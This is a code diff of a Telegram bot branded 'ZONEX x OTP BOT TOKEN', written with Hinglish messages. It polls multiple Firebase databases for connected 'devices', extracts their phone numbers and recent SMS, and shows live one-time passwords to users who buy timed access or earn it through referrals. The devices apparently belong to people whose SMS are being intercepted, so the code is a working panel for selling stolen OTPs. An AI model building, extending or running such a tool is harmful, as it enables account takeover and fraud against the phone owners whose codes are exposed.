-    for i, p in enumerate(data.get("pricing_plans",[])):
-        rows.append([
-            InlineKeyboardButton(f"📦 {p['label']} · {p['hours']}h · ₹{p['price']}", callback_data="noop"),
-            InlineKeyboardButton("🗑", callback_data=f"plan_del:{i}"),
-        ])
-    rows.append([InlineKeyboardButton("➕ Add Plan", callback_data="plan_add"),
-                 InlineKeyboardButton("◀️ Admin",    callback_data="admin")])
-    return InlineKeyboardMarkup(rows)
-
-# ─── /start ───────────────────────────────────────────────────────────────────
-async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    user  = update.effective_user
-    uid   = user.id
-    name  = user.first_name or "User"
-    uname = user.username or name
-
-    ref_uid = None
-    for arg in (ctx.args or []):
-        if arg.startswith("ref_"):
+async def fetch_devices_from_one(fb_url: str, fb_tag: str,
+                                 only_online: bool = True,
+                                 prefetched=None) -> Dict[str, dict]:
+    session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
+    result = {}
+    try:
+        clients, messages_node = prefetched or await _try_fetch_clients(session, fb_url)
+        if not clients:
+            return {}
+        phone_lookups = {}
+        lookup_ids = [
+            str(cid) for cid, info in clients.items()
+            if isinstance(info, dict)
+            and (not only_online or info.get("status") is True)
+            and not _get_mob_no(info)
+            and not isinstance(messages_node.get(cid), dict)
+        ][:50]
+        if lookup_ids:
+            lookup_results = await asyncio.gather(*[
+                _fetch_phone_lookup(session, fb_url, cid) for cid in lookup_ids
+            ], return_exceptions=True)
+            phone_lookups = {
+                cid: phone for result in lookup_results
+                if isinstance(result, tuple)
+                for cid, phone in [result]
+                if phone
+            }
+        for cid, info in clients.items():
             try:
-                r = int(arg[4:])
-                if r != uid: ref_uid = r
-            except: pass
-
-    if is_admin(uid):
-        ensure_user(uid, uname, name)
-        await update.message.reply_chat_action("typing")
-        if not device_cache:
-            asyncio.create_task(refresh_all())
-        await update.message.reply_text(
-            txt_welcome_panel(name, uid), reply_markup=kb_main(uid), parse_mode="HTML")
-        return ConversationHandler.END
-
-    if is_banned(uid):
-        await update.message.reply_text(
-            "🚫 <b>Access Denied</b>\n\n"
-            "Tumhara account ban kar diya gaya hai.\n"
-            f"<i>Admin se contact karo: {ADMIN_USERNAME}</i>",
-            parse_mode="HTML"
-        )
-        return ConversationHandler.END
-
-    if data.get("maintenance", False):
-        await update.message.reply_text(
-            "🔧 <b>Bot Maintenance Mode</b>\n"
-            f"{'━'*28}\n\n"
-            "⚙️ Bot abhi maintenance mein hai.\n"
-            "Kuch der baad wapas aao! 🙏\n\n"
-            f"<i>Help ke liye contact karo: {ADMIN_USERNAME}</i>",
-            parse_mode="HTML"
-        )
-        return ConversationHandler.END
-
-    ensure_user(uid, uname, name, referred_by=ref_uid)
-    u = data["users"][str(uid)]
-
-    await update.message.reply_chat_action("typing")
-
-    all_joined, missing = await check_channels(ctx.bot, uid)
-    if not all_joined:
-        await update.message.reply_text(
-            f"🤖 <b>ZONEX x OTP BOT TOKEN</b>\n"
-            f"{'━'*28}\n\n"
-            f"👋 <b>Welcome {name}!</b>\n\n"
-            f"Bot use karne ke liye pehle\n"
-            f"yeh channels join karo 👇",
-            parse_mode="HTML",
-            reply_markup=kb_channels(missing)
-        )
-        return ConversationHandler.END
-
-    if not u.get("channels_done"):
-        add_hours(uid, WELCOME_HOURS)
-        u["channels_done"] = True
-        u["key_verified"]  = False
-        save_data(data)
-
-        key = get_key(uid)
-
-        if ref_uid and str(ref_uid) in data["users"]:
-            rh = get_referral_hours()
-            add_hours(ref_uid, rh)
-            data["users"][str(ref_uid)]["referral_count"] = \
-                data["users"][str(ref_uid)].get("referral_count", 0) + 1
-            save_data(data)
-            try:
-                await ctx.bot.send_message(
-                    ref_uid,
-                    f"🎉 <b>Referral Bonus!</b>\n\n"
-                    f"Tumhare referral <b>{name}</b> ne join kar liya!\n"
-                    f"⏱ <b>+{rh:.0f} Hour</b> add hua tumhare account mein!",
-                    parse_mode="HTML"
-                )
-            except: pass
-
-        await update.message.reply_text(
-            f"🎉 <b>Welcome to ZONEX x OTP BOT TOKEN!</b>\n"
-            f"{'━'*28}\n\n"
-            f"🎁 <b>{WELCOME_HOURS} Hour FREE access mila!</b>\n\n"
-            f"{'─'*28}\n"
-            f"🗝 <b>Tumhari Permanent Key:</b>\n\n"
-            f"<code>{key}</code>\n\n"
-            f"{'─'*28}\n"
-            f"👆 <b>Upar se key copy karo aur yahan bhejo</b>\n"
-            f"<i>Panel turant khul jaayega ⚡</i>",
-            parse_mode="HTML"
-        )
-        return WAIT_KEY
-
-    if not u.get("key_verified"):
-        key = get_key(uid)
-        await update.message.reply_text(
-            f"🗝 <b>Key Verification</b>\n"
-            f"{'━'*28}\n\n"
-            f"Apni key copy karo aur yahan bhejo:\n\n"
-            f"<code>{key}</code>\n\n"
-            f"{'─'*28}\n"
-            f"<i>Key bhejne ke baad panel khul jaayega ⚡</i>",
-            parse_mode="HTML"
-        )
-        return WAIT_KEY
-
-    if not has_access(uid):
-        await update.message.reply_text(
-            txt_expired(name),
-            parse_mode="HTML",
-            reply_markup=kb_expired()
-        )
-        return ConversationHandler.END
-
-    if not device_cache:
-        await refresh_all()
-    await update.message.reply_text(
-        txt_welcome_panel(name, uid), reply_markup=kb_main(uid), parse_mode="HTML")
-    return ConversationHandler.END
-
-# ─── Key entry handler ────────────────────────────────────────────────────────
-async def handle_key_entry(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid  = update.effective_user.id
-    name = update.effective_user.first_name or "User"
-    text = update.message.text.strip()
-    correct_key = get_key(uid)
-
-    if text.upper() != correct_key.upper():
-        await update.message.reply_text(
-            f"❌ <b>Galat Key!</b>\n\n"
-            f"Apni sahi key neeche se copy karke send karo:\n\n"
-            f"<code>{correct_key}</code>",
-            parse_mode="HTML"
-        )
-        return WAIT_KEY
-
-    data["users"][str(uid)]["key_verified"] = True
-    save_data(data)
-
-    if not device_cache:
-        await update.message.reply_text("⏳ Data load ho raha hai...", parse_mode="HTML")
-        await refresh_all()
-
-    await update.message.reply_text(
-        f"✅ <b>Key Verified!</b> Panel khul gaya 🎉\n"
-        f"{'━'*28}\n\n"
-        + txt_welcome_panel(name, uid),
-        reply_markup=kb_main(uid),
-        parse_mode="HTML"
-    )
-    return ConversationHandler.END
-
-# ─── Button handler ───────────────────────────────────────────────────────────
-async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    global last_refresh
-    q   = update.callback_query
-    cb  = q.data
-    uid = q.from_user.id
-    nm  = q.from_user.first_name
-
-    if not is_admin(uid) and is_banned(uid):
-        await q.answer("🚫 Tumhara account ban hai!", show_alert=True)
-        return
-
-    if data.get("maintenance", False) and not is_admin(uid):
-        await q.answer("🔧 Bot maintenance mein hai! Baad mein aao.", show_alert=True)
-        return
-
-    if   cb == "refresh":             await q.answer("🔄 Refreshing...")
-    elif cb.startswith("online:"):    await q.answer("📱 Loading devices...")
-    elif cb.startswith("rfr:"):       await q.answer("🔍 Checking OTP...")
-    elif cb.startswith("pgsel:"):     await q.answer("📄 Page choose karo")
-    elif cb.startswith("allotp:"):    await q.answer("📩 Loading OTPs...")
-    elif cb.startswith("dev:"):       await q.answer("📱 Opening device...")
-    elif cb == "stats":               await q.answer("📊 Loading stats...")
-    elif cb == "user_panel":          await q.answer("🔑 Opening panel...")
-    elif cb == "buy":                 await q.answer("💰 Loading plans...")
-    elif cb.startswith("buy_plan:"): await q.answer("📦 Plan details...")
-    elif cb == "refer":               await q.answer("👥 Refer & Earn...")
-    elif cb == "admin":               await q.answer("👑 Admin Panel")
-    elif cb.startswith("pay_ok:"):    await q.answer("✅ Processing...", show_alert=False)
-    elif cb.startswith("pay_no:"):    await q.answer("❌ Processing...", show_alert=False)
-    elif cb == "main_menu":                 await q.answer("🏠 Menu")
-    elif cb == "my_key":                    await q.answer("🗝 My Key")
-    elif cb == "fb_refresh":                await q.answer("🔄 Refreshing Firebase...")
-    elif cb.startswith("fb_del:"):          await q.answer("⚠️ Confirm delete?")
-    elif cb.startswith("fb_del_ok:"):       await q.answer("🗑 Deleting...")
-    elif cb == "fb_del_cancel":             await q.answer("✅ Cancelled")
-    elif cb == "noop":                      await q.answer()
-    else:                                   await q.answer()
-
-    # ── Check channels callback ──────────────────────────────────────────────
-    if cb == "check_join":
-        all_joined, missing = await check_channels(ctx.bot, uid)
-        if not all_joined:
-            names = ", ".join(f"@{c}" for c in missing)
-            try:
-                await q.answer(f"❌ Abhi bhi join nahi kiya: {names}", show_alert=True)
+                if not isinstance(info, dict):
+                    continue
+                is_online = info.get("status") is True
+                if only_online and not is_online:
+                    continue
+                if not only_online and is_online:
+                    continue
+                phone = _get_mob_no(info)
+                if not phone:
+                    m_data = messages_node.get(cid) if isinstance(messages_node, dict) else None
+                    if not isinstance(m_data, dict):
+                        try:
+                            ext = phone_lookups.get(str(cid))
+                            if ext:
+                                phone = ext
+                        except Exception:
+                            pass
+                    if isinstance(m_data, dict) and m_data:
+                        ext = extract_phone_from_messages(m_data)
+                        if ext:
+                            phone = ext
+                if not phone:
+                    continue
+                prefixed_id = f"{fb_tag}|{cid}"
+                result[prefixed_id] = {
+                    "name": _get_device_name(info, cid),
+                    "phone": phone,
+                    "raw": info,
+                    "online": is_online,
+                    "fb_url": fb_url,
+                    "fb_tag": fb_tag,
+                    "real_cid": cid,
+                }
             except Exception:
-                try:
-                    await q.edit_message_text(
-                        f"⚠️ <b>Pehle in channels ko join karo:</b>\n\n"
-                        + "\n".join(f"• @{c}" for c in missing)
-                        + "\n\n<i>Join karne ke baad ✅ Continue Verify dabao.</i>",
-                        reply_markup=q.message.reply_markup,
-                        parse_mode="HTML",
-                    )
-                except Exception:
-                    pass
-            return
-        u = data["users"].get(str(uid))
-        if not u:
-            ensure_user(uid, q.from_user.username or nm, nm)
-            u = data["users"][str(uid)]
+                continue
+        return result
+    finally:
+        try:
+            await session.close()
+        except Exception:
+            pass
 
-        ref_uid = u.get("referred_by")
-        if not u.get("channels_done"):
-            add_hours(uid, WELCOME_HOURS)
-            u["channels_done"] = True
-            u["key_verified"]  = False
-            save_data(data)
-            key = get_key(uid)
-            await q.edit_message_text(
-                f"🎉 <b>Welcome to ZONEX x OTP BOT TOKEN!</b>\n"
-                f"{'━'*28}\n\n"
-                f"🎁 <b>{WELCOME_HOURS} Hour FREE access mila!</b>\n\n"
-                f"{'─'*28}\n"
-                f"🗝 <b>Tumhari Permanent Key:</b>\n\n"
-                f"<code>{key}</code>\n\n"
-                f"{'─'*28}\n"
-                f"👆 <b>Upar se key copy karo aur yahan bhejo</b>\n"
-                f"<i>Panel turant khul jaayega ⚡</i>",
-                parse_mode="HTML"
+
+async def fetch_counts_from_one(fb_url: str, fb_tag: str, prefetched=None) -> Tuple[int, int]:
+    session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
+    online = 0
+    offline = 0
+    try:
+        clients, _ = prefetched or await _try_fetch_clients(session, fb_url)
+        if not clients:
+            return 0, 0
+        for cid, info in clients.items():
+            try:
+                if not isinstance(info, dict):
+                    continue
+                is_online = info.get("status") is True
+                if is_online:
+                    online += 1
+                else:
+                    offline += 1
+            except Exception:
+                continue
+        return online, offline
+    finally:
+        try:
+            await session.close()
+        except Exception:
+            pass
+
+
+async def fetch_counts_all_firebases(fb_list: List[tuple], prefetched=None) -> Tuple[int, int, Dict[str, dict]]:
+    prefetched = prefetched or {}
+    tasks = [fetch_counts_from_one(url, tag, prefetched=prefetched.get(url))
+             for url, tag in fb_list]
+    results = await asyncio.gather(*tasks, return_exceptions=True)
+    total_online = 0
+    total_offline = 0
+    per_fb: Dict[str, dict] = {}
+    for (url, tag), r in zip(fb_list, results):
+        if isinstance(r, Exception) or not r:
+            per_fb[tag] = {"online": 0, "offline": 0}
+            continue
+        per_fb[tag] = {"online": r[0], "offline": r[1]}
+        total_online += r[0]
+        total_offline += r[1]
+    return total_online, total_offline, per_fb
+
+
+async def fetch_devices_all_firebases(fb_list: List[tuple],
+                                       only_online: bool = True,
+                                       max_per_fb: int = 100,
+                                       prefetched=None) -> Dict[str, dict]:
+    prefetched = prefetched or {}
+    tasks = [fetch_devices_from_one(url, tag, only_online,
+                                     prefetched=prefetched.get(url))
+             for url, tag in fb_list]
+    results = await asyncio.gather(*tasks, return_exceptions=True)
+    merged = {}
+    for r in results:
+        if isinstance(r, Exception) or not r:
+            continue
+        for k, v in list(r.items())[:max_per_fb]:
+            merged[k] = v
+    return merged
+
+
+async def refresh_global_device_cache():
+    global global_device_cache, _last_refresh_time
+    if not global_fb_list:
+        global_device_cache = {
+            "devices": {}, "online_count": 0, "offline_count": 0,
+            "per_fb": {},
+            "updated_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+        }
+        _save_global_device_cache(global_device_cache)
+        _last_refresh_time = time.monotonic()
+        return global_device_cache
+    try:
+        devices_task = fetch_devices_all_firebases(
+            global_fb_list, only_online=True, max_per_fb=150)
+        counts_task = fetch_counts_all_firebases(global_fb_list)
+        devices, (online_count, offline_count, per_fb) = await asyncio.gather(
+            devices_task, counts_task)
+        global_device_cache = {
+            "devices": devices or {},
+            "online_count": len(devices or {}),
+            "raw_online_count": online_count,
+            "offline_count": offline_count,
+            "per_fb": per_fb or {},
+            "updated_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+        }
+        _save_global_device_cache(global_device_cache)
+        _last_refresh_time = time.monotonic()
+    except Exception as exc:
+        logger.error("global device cache refresh failed: %s", exc)
+    return global_device_cache
+
+
+async def _global_device_refresh_loop():
+    global _last_refresh_time
+    while True:
+        try:
+            await refresh_global_device_cache()
+            _last_refresh_time = time.monotonic()
+            await asyncio.sleep(ADMIN_DEVICE_REFRESH_INTERVAL)
+        except asyncio.CancelledError:
+            raise
+        except Exception as exc:
+            logger.error("global device refresh loop: %s", exc)
+            await asyncio.sleep(ADMIN_DEVICE_REFRESH_INTERVAL)
+
+
+async def fetch_last_sms(fb_url: str, device_id: str, limit: int = FB_MESSAGES_LIMIT):
+    session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
+    try:
+        url = build_fb_endpoint(fb_url, f"messages/{device_id}",
+                                query=f'orderBy="$key"&limitToLast={limit}')
+        data, status, _ = await fb_get_json(session, url)
+        if status == "SUCCESS" and isinstance(data, (dict, list)):
+            return _newest_with_keys(data, limit=limit)
+        url = build_fb_endpoint(fb_url, f"messages/{device_id}")
+        data, status, _ = await fb_get_json(session, url)
+        if status != "SUCCESS" or not isinstance(data, (dict, list)):
+            return []
+        return _newest_with_keys(data, limit=limit)
+    finally:
+        try:
+            await session.close()
+        except Exception:
+            pass
+
+
+# ============================================================
+# SESSION STORE
+# ============================================================
+user_sessions: Dict[int, dict] = {}
+sms_monitor_tasks: Dict[int, asyncio.Task] = {}
+sms_monitor_state: Dict[int, dict] = {}
+admin_panel_live_tasks: Dict[int, asyncio.Task] = {}
+bot_instance: Optional[Bot] = None
+BOT_USERNAME: str = "Otp_random_bot"
+
+
+# ============================================================
+# FORCE JOIN HELPERS
+# ============================================================
+def _is_member_status(status: str) -> bool:
+    return status in {"member", "administrator", "creator"}
+
+
+async def get_unjoined_channels(bot, user_id: int) -> List[dict]:
+    unjoined = []
+    if user_id in ADMIN_IDS:
+        return unjoined
+    for channel in REQUIRED_CHANNELS:
+        try:
+            member = await bot.get_chat_member(chat_id=channel["id"], user_id=user_id)
+            if not _is_member_status(member.status):
+                unjoined.append(channel)
+        except Exception:
+            unjoined.append(channel)
+    return unjoined
+
+
+async def check_force_join(bot, user_id: int) -> bool:
+    if user_id in ADMIN_IDS:
+        return True
+    if not REQUIRED_CHANNELS:
+        return True
+    for channel in REQUIRED_CHANNELS:
+        try:
+            member = await bot.get_chat_member(chat_id=channel["id"], user_id=user_id)
+            if not _is_member_status(member.status):
+                return False
+        except Exception:
+            return False
+    return True
+
+
+async def _check_required_channels(bot, uid: int):
+    missing = []
+    for channel in REQUIRED_CHANNELS:
+        try:
+            member = await bot.get_chat_member(chat_id=channel["id"], user_id=uid)
+            if not _is_member_status(member.status):
+                missing.append(channel["label"])
+        except Exception as exc:
+            logger.warning("force join check failed for %s: %s", channel["id"], exc)
+            missing.append(channel["label"])
+    return not missing, missing
+
+
+def build_dynamic_force_join_keyboard(unjoined_channels: List[dict]) -> InlineKeyboardMarkup:
+    rows: List[List[InlineKeyboardButton]] = []
+    styles = ["danger", "primary", "danger", "primary"]
+    for i, c in enumerate(unjoined_channels):
+        style = styles[i % len(styles)]
+        try:
+            btn = InlineKeyboardButton(
+                text=f"𝗝𝗢𝗜𝗡 {c.get('label','CHANNEL')[:25]}",
+                url=c["url"],
+                api_kwargs={"style": style}
             )
-            ctx.user_data["waiting_key"] = True
+        except TypeError:
+            btn = InlineKeyboardButton(
+                text=f"𝗝𝗢𝗜𝗡 {c.get('label','CHANNEL')[:25]}", url=c["url"])
+        rows.append([btn])
+    try:
+        check_btn = InlineKeyboardButton(
+            text="✅ 𝗖𝗛𝗘𝗖𝗞 𝗠𝗘𝗠𝗕𝗘𝗥𝗦𝗛𝗜𝗣",
+            callback_data="force_verify",
+            api_kwargs={"style": "success"})
+    except TypeError:
+        check_btn = InlineKeyboardButton(
+            text="✅ 𝗖𝗛𝗘𝗖𝗞 𝗠𝗘𝗠𝗕𝗘𝗥𝗦𝗛𝗜𝗣", callback_data="force_verify")
+    rows.append([check_btn])
+    return InlineKeyboardMarkup(rows)
 
-            if ref_uid and str(ref_uid) in data["users"]:
-                rh = get_referral_hours()
-                add_hours(ref_uid, rh)
-                data["users"][str(ref_uid)]["referral_count"] = \
-                    data["users"][str(ref_uid)].get("referral_count", 0) + 1
-                save_data(data)
-                try:
-                    await ctx.bot.send_message(
-                        ref_uid,
-                        f"🎉 <b>Referral Bonus!</b>\n\n"
-                        f"Tumhara referral join ho gaya!\n"
-                        f"⏱ <b>+{rh:.0f} Hour</b> add hua!",
-                        parse_mode="HTML"
-                    )
-                except: pass
+
+def _force_join_kb():
+    rows = []
+    for channel in REQUIRED_CHANNELS:
+        if channel.get("url"):
+            try:
+                rows.append([InlineKeyboardButton(
+                    f"🔗 𝗝𝗢𝗜𝗡 {channel['label']}",
+                    url=channel["url"],
+                    api_kwargs={"style": "primary"})])
+            except TypeError:
+                rows.append([InlineKeyboardButton(
+                    f"🔗 𝗝𝗢𝗜𝗡 {channel['label']}", url=channel["url"])])
+    rows.append([styled_button("✅ 𝗩𝗘𝗥𝗜𝗙𝗬 𝗝𝗢𝗜𝗡", "force_verify", "success")])
+    return InlineKeyboardMarkup(rows)
+
+
+def build_forcejoin_caption(first_name: str = "User") -> str:
+    return (
+        "🔗 𝗖𝗛𝗔𝗡𝗡𝗘𝗟 𝗝𝗢𝗜𝗡 𝗥𝗘𝗤𝗨𝗜𝗥𝗘𝗗\n\n"
+        f"👋 Hi {first_name}!\n\n"
+        "Join all channels below, then tap\n"
+        "✅ 𝗖𝗛𝗘𝗖𝗞 𝗠𝗘𝗠𝗕𝗘𝗥𝗦𝗛𝗜𝗣"
+    )
+
+
+def build_welcome_caption_joined(first_name: str, user_id: int) -> str:
+    safe_name = (first_name or "User").strip()
+    refer_link = f"https://t.me/{BOT_USERNAME}?start=ref_{user_id}"
+
+    if user_id in ADMIN_IDS:
+        remaining = "Unlimited ♾️"
+    else:
+        remaining = format_remaining_time(user_id)
+
+    rec = _ensure_user_record(user_id)
+    ref_count = rec.get("referral_count", 0)
+
+    return (
+        f"🌸 𝗛𝗶𝗶 {safe_name} ⚡\n\n"
+        "🚀 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝘁𝗼 𝗢𝗧𝗣 𝗕𝗼𝘁 ✴️\n\n"
+        f"⏳ 𝗔𝗖𝗖𝗘𝗦𝗦 : {remaining}\n\n"
+        f"🔗 𝗬𝗢𝗨𝗥 𝗥𝗘𝗙𝗘𝗥𝗥𝗔𝗟 𝗟𝗜𝗡𝗞 :\n<code>{refer_link}</code>\n\n"
+        f"📊 𝗧𝗢𝗧𝗔𝗟 𝗥𝗘𝗙𝗘𝗥𝗥𝗔𝗟𝗦 : {ref_count}\n\n"
+        "🎁 𝟭 𝗥𝗘𝗙𝗘𝗥 = 𝟯 𝗛𝗢𝗨𝗥𝗦 𝗔𝗖𝗖𝗘𝗦𝗦\n\n"
+        "👇 𝗧𝗮𝗽 𝗯𝗲𝗹𝗼𝘄 𝘁𝗼 𝘀𝘁𝗮𝗿𝘁"
+    )
+
+
+# ============================================================
+# CAPTCHA
+# ============================================================
+def _new_math_captcha():
+    a = random.randint(2, 20)
+    b = random.randint(2, 20)
+    op = random.choice(("+", "-", "×"))
+    answer = a + b if op == "+" else a - b if op == "-" else a * b
+    return f"{a} {op} {b}", answer
+
+
+# ============================================================
+# SEND WELCOME
+# ============================================================
+async def send_welcome_photo(chat_id: int, first_name: str, *,
+                              user_id: int = 0,
+                              show_force_join: bool,
+                              reply_markup=None, bot=None):
+    try:
+        if show_force_join:
+            caption = build_forcejoin_caption(first_name)
         else:
-            ctx.user_data["waiting_key"] = True
-            key = get_key(uid)
-            await q.edit_message_text(
-                f"🗝 <b>Key Verification</b>\n"
-                f"{'━'*28}\n\n"
-                f"Apni key copy karo aur yahan bhejo:\n\n"
-                f"<code>{key}</code>\n\n"
-                f"{'─'*28}\n"
-                f"<i>Key bhejne ke baad panel khul jaayega ⚡</i>",
-                parse_mode="HTML"
-            )
-        return
+            caption = build_welcome_caption_joined(first_name, user_id)
+        payload = {
+            "chat_id": chat_id,
+            "photo": WELCOME_IMAGE_URL,
+            "caption": _bold_blockquote(caption),
+            "parse_mode": "HTML",
+        }
+        if reply_markup is not None:
+            if hasattr(reply_markup, "to_dict"):
+                payload["reply_markup"] = reply_markup.to_dict()
+            else:
+                payload["reply_markup"] = reply_markup
+        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
+        async with aiohttp.ClientSession() as session:
+            async with session.post(url, json=payload,
+                                     timeout=aiohttp.ClientTimeout(total=15)) as resp:
+                data = await resp.json()
+                if data.get("ok"):
+                    return
+                if bot:
+                    await bot.send_message(
+                        chat_id=chat_id, text=_bold_blockquote(caption),
+                        parse_mode="HTML", reply_markup=reply_markup)
+    except Exception as e:
+        logger.error(f"[WELCOME] error: {e}")
 
-    # ── Access check (non-admin users) ──────────────────────────────────────
-    if (not is_admin(uid) and not has_access(uid)
-            and cb not in ("buy","refer","noop","check_join")
-            and not cb.startswith("buy_plan:")):
-        await q.answer("❌ Access expired! Plan kharido ya refer karo.", show_alert=True)
-        await q.edit_message_text(
-            txt_expired(nm),
-            parse_mode="HTML",
-            reply_markup=kb_expired()
-        )
-        return
 
-    # ── Main Menu ────────────────────────────────────────────────────────────
-    if cb == "main_menu":
-        await q.edit_message_text(txt_welcome_panel(nm, uid), reply_markup=kb_main(uid),
-                                   parse_mode="HTML")
+# ============================================================
+# ACCESS MIDDLEWARE
+# ============================================================
+async def _require_access(update: Update, context: ContextTypes.DEFAULT_TYPE,
+                          *, edit_target=None):
+    user = update.effective_user
+    uid = user.id
 
-    elif cb.startswith("pgsel:"):
-        parts    = cb.split(":")
-        cur_page = int(parts[1]) if len(parts) > 2 else 0
-        total    = int(parts[2]) if len(parts) > 2 else int(parts[1])
-        rows     = []
-        row      = []
-        for p in range(total):
-            label = f"✅ {p+1}" if p == cur_page else str(p+1)
-            row.append(InlineKeyboardButton(label, callback_data=f"online:{p}"))
-            if len(row) == 5:
-                rows.append(row)
-                row = []
-        if row:
-            rows.append(row)
-        rows.append([InlineKeyboardButton("◀️ Back", callback_data=f"online:{cur_page}")])
-        try:
-            await q.edit_message_text(
-                f"📄 <b>Page Select karo</b>\n"
-                f"<i>Total {total} pages available hai</i>",
-                reply_markup=InlineKeyboardMarkup(rows),
-                parse_mode="HTML")
-        except Exception:
-            pass
-
-    elif cb.startswith("online:"):
-        pg = int(cb.split(":")[1])
-        try:
-            await q.edit_message_text(
-                "🔄 <b>Syncing all Firebase DBs…</b>\n\n"
-                "<i>Ek second — sab ka data akatha ho raha hai.</i>",
-                parse_mode="HTML")
-        except Exception:
-            pass
-        # Full refresh: clients + OTPs (sirf OTP wale numbers list ke liye)
-        async def _safe_full(cfg):
+    # 1) Maintenance
+    if maintenance_mode and uid not in ADMIN_IDS:
+        maintenance_text = _bold_blockquote(
+            "🛠️ 𝗕𝗢𝗧 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡 ⚙️")
+        if edit_target is not None and update.callback_query:
             try:
-                await refresh_firebase(cfg)
-            except Exception as e:
-                logger.warning(f"full refresh [{cfg['label']}]: {e}")
-        await asyncio.gather(*[_safe_full(cfg) for cfg in data["firebase_configs"]])
-
-        devs = all_online()
-        if not devs:
-            await q.edit_message_text(
-                "🔴 <b>Koi active OTP number nahi</b>\n\n"
-                "<i>Sirf un numbers ko dikhaya jata hai\njinki last 3 hour mein OTP aayi ho.</i>",
-                reply_markup=kb_back(), parse_mode="HTML"); return
-        await q.edit_message_text(
-            f"📱 <b>OTP Active Numbers</b>  ·  <code>{len(devs)}</code>\n"
-            f"<i>🕐 Sync: {now_dt().strftime('%H:%M:%S')}</i>\n"
-            f"<i>Sirf jinki OTP aa rahi hai</i>",
-            reply_markup=kb_online(devs, pg), parse_mode="HTML")
-
-    elif cb.startswith("dev:"):
-        parts = cb.split(":", 3)
-        esc   = parts[1]
-        did   = parts[2]
-        page  = int(parts[3]) if len(parts) > 3 else 0
-        lb    = resolve_label(esc)
-        try:
-            await q.edit_message_text(txt_device_card(lb, did),
-                                       reply_markup=kb_device(lb, did, page), parse_mode="HTML")
-        except Exception:
-            pass
-
-    elif cb.startswith("rfr:"):
-        parts = cb.split(":", 3)
-        esc   = parts[1]
-        did   = parts[2]
-        page  = int(parts[3]) if len(parts) > 3 else 0
-        lb    = resolve_label(esc)
-        cfg   = next((c for c in data["firebase_configs"] if c["label"]==lb), None)
-        devinfo = device_cache.get(lb, {}).get(did, {})
-
-        try:
-            await q.edit_message_text(txt_device_card(lb, did),
-                                      reply_markup=kb_device(lb, did, page),
-                                      parse_mode="HTML")
-        except Exception as _e:
-            logger.warning(f"rfr card edit: {_e}")
-
-        # ── Snapshot cache BEFORE fetch (auto_fetch keeps it current every 10s) ─
-        pre_otps = otp_cache.get(lb, {}).get(did, [])
-        pre_key  = (pre_otps[0]["otp"], pre_otps[0]["sender"], pre_otps[0]["time"]) \
-                   if pre_otps else None
-
-        # ── Fetch fresh OTPs from Firebase ────────────────────────────────────
-        fresh_otps = list(pre_otps)
-        if cfg:
-            try:
-                fetched, _ = await fetch_otps(cfg["url"], cfg.get("key",""), did)
-                if fetched:
-                    otp_cache.setdefault(lb, {})[did] = fetched
-                    fresh_otps = fetched
-            except Exception as fe:
-                logger.warning(f"rfr fetch: {fe}")
-
-        # ── Decide: is the top OTP "fresh enough" to alert? ──────────────────
-        # Fresh = arrived within last 30s (by timestamp) OR is brand-new vs cache
-        # This handles 4/5/6/8-digit OTPs regardless of timestamp parse success.
-        tap_time = now_dt()
-        cutoff   = tap_time - timedelta(seconds=30)
-
-        otp_to_show = None
-        if fresh_otps:
-            top = fresh_otps[0]
-            top_key = (top["otp"], top["sender"], top["time"])
-            top_dt  = top.get("_dt")
-            is_recent  = (top_dt is not None and top_dt >= cutoff)
-            is_new_otp = (top_key != pre_key)          # not in cache at tap time → new
-            if is_recent or is_new_otp:
-                otp_to_show = top
-
-        # ── If nothing fresh yet, wait up to 30s for a brand-new OTP ─────────
-        if otp_to_show is None and cfg:
-            known_key = (fresh_otps[0]["otp"], fresh_otps[0]["sender"], fresh_otps[0]["time"]) \
-                        if fresh_otps else None
-            deadline = asyncio.get_event_loop().time() + 30
-            while asyncio.get_event_loop().time() < deadline:
-                await asyncio.sleep(3)
-                try:
-                    polled, _ = await fetch_otps(cfg["url"], cfg.get("key",""), did)
-                except Exception:
-                    polled = []
-                if polled:
-                    otp_cache.setdefault(lb, {})[did] = polled
-                    top     = polled[0]
-                    top_key = (top["otp"], top["sender"], top["time"])
-                    # Any OTP different from what was there at tap time is brand-new
-                    if top_key != known_key:
-                        otp_to_show = top
-                        break
-
-        # ── Send alert only if we found a fresh / new OTP ─────────────────────
-        if otp_to_show:
-            devinfo = device_cache.get(lb, {}).get(did, devinfo)
-            try:
-                await ctx.bot.send_message(
-                    uid, txt_otp_alert(lb, did, otp_to_show, devinfo), parse_mode="HTML")
-            except Exception as ae:
-                logger.warning(f"rfr alert: {ae}")
-            try:
-                await q.edit_message_text(txt_device_card(lb, did),
-                                          reply_markup=kb_device(lb, did, page),
-                                          parse_mode="HTML")
+                cq = update.callback_query
+                if getattr(cq.message, "photo", None):
+                    await cq.edit_message_caption(
+                        caption=maintenance_text, parse_mode="HTML")
+                else:
+                    await cq.edit_message_text(
+                        maintenance_text, parse_mode="HTML")
             except Exception:
                 pass
+        elif update.effective_message:
+            try:
+                await update.effective_message.reply_text(
+                    maintenance_text, parse_mode="HTML")
+            except Exception:
+                pass
+        return False
 
-    elif cb.startswith("allotp:"):
-        parts = cb.split(":", 3)
-        esc   = parts[1]
-        did   = parts[2]
-        page  = int(parts[3]) if len(parts) > 3 else 0
-        lb    = resolve_label(esc)
-        otps  = otp_cache.get(lb, {}).get(did, [])
-        if not otps:
-            txt = f"📩 <b>OTPs</b> — <code>{did[:16]}</code>\n\n❌ Koi OTP nahi."
+    # 2) Force Join
+    if REQUIRED_CHANNELS and uid not in ADMIN_IDS:
+        joined = await check_force_join(context.bot, uid)
+        user_access_state[uid] = joined
+        if not joined:
+            verified_access_users.discard(uid)
+            context.user_data.pop("force_join_captcha", None)
